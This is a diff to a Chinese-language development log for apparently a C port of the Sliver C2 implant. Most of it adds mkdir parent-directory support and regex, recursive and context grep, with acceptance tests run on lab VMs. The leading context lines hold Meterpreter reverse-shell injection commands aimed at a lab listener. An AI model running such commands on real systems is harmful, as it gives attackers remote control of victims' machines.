@@ -3502,3 +3502,101 @@ $env:PATH = "D:\GOPATH\src\C2\sliver\output\msfshim;" + $env:PATH
   `msf-inject --pid 1 --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444` → `[!] Failed to inject payload:`（空，no-op 成功）；
   `msf --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444` → 同（成功）。
 - 结论：`execute-shellcode` / `msf` / `msf-inject` 双平台**验收 PASS**；`104 §57` 整节收口；`97 #104`、`114` 同步更新。
+
+---
+
+## 58. `mkdir` 父目录 + `grep` 递归/正则/上下文（2026-12-19，待验收）
+
+### 58.1 改了什么（子模块 `8552d14`）
+
+| 项 | 之前 | 现在 |
+|---|---|---|
+| `mkdir a/b/c`（父目录不存在） | `114` 记"不建父目录"——实际 handler 早已调用 `sliver_fs_mkdirs`（`src/core/fileio.c`）；缺的是测试与验收 | 已确认语义同 Go `os.MkdirAll`：逐级建目录、已存在目录算成功、已存在**文件**报错；`test_platform` 新增 5 条 `mkdirs` 断言（WSL 通过） |
+| `grep -r <目录>` | 报 `grep: path is a directory (recursive search is not supported)`；Windows 曾报 `grep: cannot read path` | 目录遍历（`Recursive` 决定是否进子目录，跳过符号链接目录，深度上限 16）；支持 `目录/glob`（`filter`）；每文件一组结果写入 `Grep.Results` map（多文件编码 `sliver_grep_encode_files`） |
+| `grep -i` / `grep -e` | C 侧是 `strstr` 子串匹配，client 发来的 `(?i)hello`、`(^|\s)hello(\s|$)` 被当字面量 | 新增自包含 Go-regexp 子集引擎 `src/core/regex.c`（`include/sliver/regex.h`）：`(?i)/(?m)/(?s)` 前缀与 `(?i:...)`、分组 `()`、分支 `|`、`* + ? {m,n}`、字符类 `[...]`/`[^...]`、`\d \D \s \S \w \W \b \B`、`^ $ .`、转义；每行**全部**匹配位置（`GrepLinePosition` 多条） |
+| 上下文 `-A/-B/-C` | 旧实现 `-A 1/-B 1` 在 Windows 上无上下文块（`-A 3` 有） | 重写：before 用 3 行环形缓冲（含匹配行之前的行，排除匹配行本身），after 用 pending 队列（匹配行之后的 N 行，含后续匹配行，同 Go）；上限 3 行（与 client 的 `-A/-B/-C` 实际值对应） |
+| 无效正则 | 按字面匹配 | `Response.Err` = `There was a problem with the supplied search pattern: <原因>`（Go 文案） |
+| 二进制/非 UTF-8 | 当普通文本 | 行不是合法 UTF-8 → `IsBinary=true`；该行只回 `LineNumber`（无 Line/Positions，同 Go） |
+
+测试：`tests/unit/test_grep.c`（ctest `grep_rpc`，9 组：子串、`(?i)`、上下文、`-e` 形态、目录非递归、目录递归、无效正则、无命中、字符类+分支）；
+`tests/unit/test_platform.c` 的 `mkdirs` 断言。WSL gate-ON ctest **20 项 19 通过**（只有旧的 `config_self_check` 失败）；MinGW/MSVC gate-ON/OFF 构建通过。
+
+### 58.2 验收准备（一次性）
+
+- 用新子模块 `8552d14` 重新 `generate-cpp`（Windows mingw + Linux zig 各一次），VM 上运行，`use` 会话；server 不用重编。
+- 目标机测试文件（操作者本机先建好，再 `upload` 上去）：
+
+`a.txt`（5 行，第 2 行是 HELLO、第 4 行是 hello）：
+```text
+line1 alpha
+line2 HELLO world
+line3 beta
+line4 hello
+line5 gamma
+```
+
+`b.txt`（3 行）：
+```text
+top
+hello sub
+end
+```
+
+- Linux 目标（Kali）：`mkdir /tmp/grepdemo`；`mkdir /tmp/grepdemo/sub`；`upload a.txt /tmp/grepdemo/a.txt`；`upload b.txt /tmp/grepdemo/sub/b.txt`
+- Windows 目标：`mkdir C:\Users\Dokey\Desktop\grepdemo`；`mkdir C:\Users\Dokey\Desktop\grepdemo\sub`；`upload a.txt C:\Users\Dokey\Desktop\grepdemo\a.txt`；`upload b.txt C:\Users\Dokey\Desktop\grepdemo\sub\b.txt`
+
+### 58.3 验收步骤（每条一行命令；Windows/Linux 同样跑，路径换成对应系统的）
+
+**S1 `mkdir` 父目录链**
+```text
+mkdir <DEMO>/deep/level1/level2
+ls <DEMO>/deep/level1
+mkdir <DEMO>/deep/level1/level2
+mkdir <DEMO>/a.txt
+```
+期望：
+1. 第一条成功（`PrintMkdir` 只打印路径），`ls` 能看到 `level2`；
+2. 再 `mkdir` 同一路径仍然成功（已存在目录 = 成功）；
+3. `mkdir <DEMO>/a.txt`（已存在的**文件**）→ 报错（`mkdir ...: ...`），不能显示成功。
+（Linux 的 `<DEMO>` = `/tmp/grepdemo`；Windows 的 `<DEMO>` = `C:\Users\Dokey\Desktop\grepdemo`）
+
+**S2 `grep` 单文件 + 上下文**
+```text
+grep hello <DEMO>/a.txt
+grep hello <DEMO>/a.txt -A 1 -B 1
+```
+期望：
+- 第一条：`Found 1 matching line for hello in <DEMO>/a.txt`，下面 `a.txt: Line 4: hello`（匹配文字高亮为粗红）；
+- 第二条：`Found 1 matching line ...`，显示 `a.txt (match on line 4)` + 上下文块（前 1 行 `line3 beta`、匹配行 `line4 hello`、后 1 行 `line5 gamma`）。
+
+**S3 `-i`（大小写不敏感）与 `-e`（整词）**
+```text
+grep hello <DEMO>/a.txt -i
+grep hello <DEMO>/a.txt -e
+```
+期望：
+- `-i`：`Found 2 matching lines`，命中 `Line 2: HELLO world` 和 `Line 4: hello`（client 把 `-i` 变成 `(?i)` 前缀，植入体按 Go 正则解释）；
+- `-e`：`Found 1 matching line`，只命中第 4 行（client 发 `(^|\s)hello(\s|$)`）。
+
+**S4 `grep -r` 目录（递归 vs 非递归）**
+```text
+grep hello <DEMO> -r
+grep hello <DEMO>
+```
+期望：
+- 带 `-r`：`Found 2 matching lines`，包含 `a.txt` 第 4 行和 `sub/b.txt` 第 2 行（两个文件路径都出现）；
+- 不带 `-r`：`Found 1 matching line`，只有 `a.txt` 第 4 行（不进 `sub/`）。
+
+**S5 无命中 / 无效正则**
+```text
+grep zzz_absent <DEMO>/a.txt
+grep "(" <DEMO>/a.txt
+```
+期望：
+- `Found 0 matching lines`（无错误）；
+- `There was a problem with the supplied search pattern: ...`（`Response.Err`，不是 0 命中）。
+
+### 58.4 判据
+
+- S1 三条全符合；S2 两条输出与上下文块符合；S3 命中行数 2 / 1；S4 命中行数 2（含 `sub/b.txt`）/ 1；S5 分别为 0 命中与错误文案。
+- 任何一条不符，把控制台输出贴回来（含 `grep ...` 整行与 `Found N` 行）。
